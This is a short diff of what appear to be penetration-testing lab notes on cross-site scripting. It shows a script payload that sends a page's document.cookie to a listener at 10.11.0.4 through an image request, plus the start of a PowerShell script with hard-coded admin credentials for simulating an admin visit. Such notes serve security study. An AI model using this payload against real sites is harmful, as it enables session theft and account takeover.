@@ -5,10 +5,11 @@
 - Img src
 - Powershell admin simulate visit site script
 
+
 `<script>new Image().src="http://10.11.0.4/cool.jpg?output="+document.cookie;</script>`
 
 
-admin_login.ps1
+`admin_login.ps1`
 
 `$username="admin" `\
 `$password="p@ssw0rd"`\
